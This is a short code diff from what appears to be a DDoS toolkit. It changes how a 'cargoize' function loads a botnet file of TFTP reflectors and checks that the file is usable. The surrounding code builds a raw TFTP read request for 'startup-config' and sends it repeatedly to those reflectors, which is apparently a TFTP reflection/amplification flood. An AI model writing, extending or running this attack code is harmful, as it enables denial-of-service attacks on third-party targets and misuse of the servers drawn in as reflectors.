@@ -26,13 +26,9 @@ tftp_file = "botnet/tftp.txt"
 def cargoize(ip, rounds):
     n=0
     try:
-        from core._botnet import load_botnet_file, warn_placeholders
-        reflectors, _empty, _all_placeholder = load_botnet_file(tftp_file)
-        if _empty:
-            print("[Error] [AI] [CARGO] botnet/tftp.txt is empty -> [Aborting!]")
-            return
-        if _all_placeholder:
-            warn_placeholders("CARGO", tftp_file, kind="tftp")
+        from core._botnet import roster_for
+        reflectors, _usable = roster_for("CARGO", tftp_file, kind="tftp")
+        if not _usable:
             return
         payload = b'\x00\x01' + b'startup-config\x00' + b'netascii\x00'
         for x in range(int(rounds)):
